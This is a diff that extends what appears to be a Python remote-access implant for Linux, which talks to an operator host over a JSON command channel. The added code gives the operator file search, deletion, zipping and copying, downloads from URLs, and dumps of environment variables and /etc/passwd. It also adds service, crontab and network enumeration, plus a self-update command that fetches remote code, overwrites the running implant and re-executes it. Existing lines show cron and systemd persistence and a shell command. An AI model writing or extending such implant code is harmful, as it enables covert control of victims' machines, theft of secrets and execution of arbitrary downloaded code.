@@ -5,17 +5,21 @@ Speaks the same newline-delimited JSON command channel as the Windows implant.
 Standard library only, so it runs on any Python 3.8+ host.
 """
 import base64
+import hashlib
 import json
 import os
 import platform
 import select
+import shutil
 import socket
 import struct
 import subprocess
 import sys
 import threading
 import time
+import urllib.request
 import uuid
+import zipfile
 
 HOST = "REPLACE_HOST"
 PORT = 8443
@@ -214,6 +218,77 @@ def persist(remove=False):
     return "persistence installed: cron @reboot + systemd user unit"
 
 
+def list_files(root, pattern):
+    import glob
+    root = root or os.getcwd()
+    hits = []
+    try:
+        for path in glob.glob(os.path.join(root, "**", pattern), recursive=True)[:200]:
+            try:
+                hits.append({"path": path, "size": os.path.getsize(path),
+                             "modified": time.strftime("%Y-%m-%dT%H:%M:%S", time.localtime(os.path.getmtime(path)))})
+            except OSError:
+                pass
+        return {"ok": True, "data": json.dumps(hits, separators=(",", ":"))}
+    except Exception as exc:
+        return {"ok": False, "data": "%s: %s" % (type(exc).__name__, exc)}
+
+
+def fs_op(kind, arg):
+    try:
+        if kind == "mkdir":
+            os.makedirs(arg, exist_ok=True)
+            return {"ok": True, "data": "created " + arg}
+        if kind == "rm":
+            if os.path.isdir(arg) and not os.path.islink(arg):
+                shutil.rmtree(arg)
+            else:
+                os.remove(arg)
+            return {"ok": True, "data": "removed " + arg}
+        if kind in ("mv", "cp"):
+            if "\x1f" not in arg:
+                return {"ok": False, "data": "expected: src<US>dst"}
+            src, dst = arg.split("\x1f", 1)
+            if kind == "mv":
+                shutil.move(src, dst)
+            else:
+                if os.path.isdir(src):
+                    shutil.copytree(src, dst)
+                else:
+                    shutil.copy2(src, dst)
+            return {"ok": True, "data": "%s %s -> %s" % (kind, src, dst)}
+        if kind == "hash":
+            h = hashlib.sha256()
+            with open(arg, "rb") as fh:
+                for block in iter(lambda: fh.read(65536), b""):
+                    h.update(block)
+            return {"ok": True, "data": "SHA256 %s  %s" % (h.hexdigest(), arg)}
+        if kind == "zip":
+            src, dst = arg.split("\x1f", 1)
+            with zipfile.ZipFile(dst, "w", zipfile.ZIP_DEFLATED) as zf:
+                if os.path.isdir(src):
+                    for base, _, names in os.walk(src):
+                        for n in names:
+                            full = os.path.join(base, n)
+                            zf.write(full, os.path.relpath(full, src))
+                else:
+                    zf.write(src, os.path.basename(src))
+            return {"ok": True, "data": "zipped %s -> %s" % (src, dst)}
+        if kind == "unzip":
+            src, dst = arg.split("\x1f", 1)
+            os.makedirs(dst, exist_ok=True)
+            with zipfile.ZipFile(src) as zf:
+                zf.extractall(dst)
+            return {"ok": True, "data": "unzipped %s -> %s" % (src, dst)}
+        if kind == "fetch":
+            src, dst = arg.split("\x1f", 1)
+            urllib.request.urlretrieve(src, dst)
+            return {"ok": True, "data": "fetched %d bytes -> %s" % (os.path.getsize(dst), dst)}
+        return {"ok": False, "data": "unsupported op"}
+    except Exception as exc:
+        return {"ok": False, "data": "%s: %s" % (type(exc).__name__, exc)}
+
+
 def handle_command(kind, arg):
     global DELAY, JIT
     if kind == "shell":
@@ -224,6 +299,51 @@ def handle_command(kind, arg):
         return {"ok": True, "data": json.dumps(sysinfo(), separators=(",", ":"))}
     if kind == "list":
         return list_dir(arg)
+    if kind == "cd":
+        try:
+            os.chdir(arg or os.path.expanduser("~"))
+            return {"ok": True, "data": os.getcwd()}
+        except Exception as exc:
+            return {"ok": False, "data": str(exc)}
+    if kind == "pwd":
+        return {"ok": True, "data": os.getcwd()}
+    if kind == "env":
+        return {"ok": True, "data": json.dumps(dict(os.environ), separators=(",", ":"))}
+    if kind == "find":
+        root = os.getcwd()
+        pattern = arg or "*"
+        if "\x1f" in arg:
+            root, pattern = arg.split("\x1f", 1)
+        return list_files(root, pattern)
+    if kind in ("mkdir", "rm", "mv", "cp", "hash", "zip", "unzip", "fetch"):
+        return fs_op(kind, arg)
+    if kind == "services":
+        out = subprocess.run("systemctl list-units --type=service --no-pager --plain | head -400", shell=True, capture_output=True, text=True)
+        if out.returncode != 0:
+            out = subprocess.run("service --status-all", shell=True, capture_output=True, text=True)
+        return {"ok": True, "data": out.stdout + out.stderr}
+    if kind == "tasks":
+        out = subprocess.run("crontab -l", shell=True, capture_output=True, text=True)
+        return {"ok": True, "data": out.stdout + out.stderr}
+    if kind == "users":
+        try:
+            with open("/etc/passwd") as fh:
+                return {"ok": True, "data": fh.read()}
+        except Exception as exc:
+            return {"ok": False, "data": str(exc)}
+    if kind == "netstat":
+        out = subprocess.run("ss -tunap 2>/dev/null || netstat -tunap", shell=True, capture_output=True, text=True)
+        return {"ok": True, "data": out.stdout + out.stderr}
+    if kind == "update":
+        if not arg:
+            return {"ok": False, "data": "update needs a URL"}
+        try:
+            tmp = "/tmp/wta_update.py"
+            urllib.request.urlretrieve(arg, tmp)
+            shutil.copy2(tmp, os.path.abspath(__file__))
+            os.execv(sys.executable, [sys.executable, os.path.abspath(__file__)])
+        except Exception as exc:
+            return {"ok": False, "data": str(exc)}
     if kind == "clipboard":
         return clipboard(arg)
     if kind == "selfdestruct":
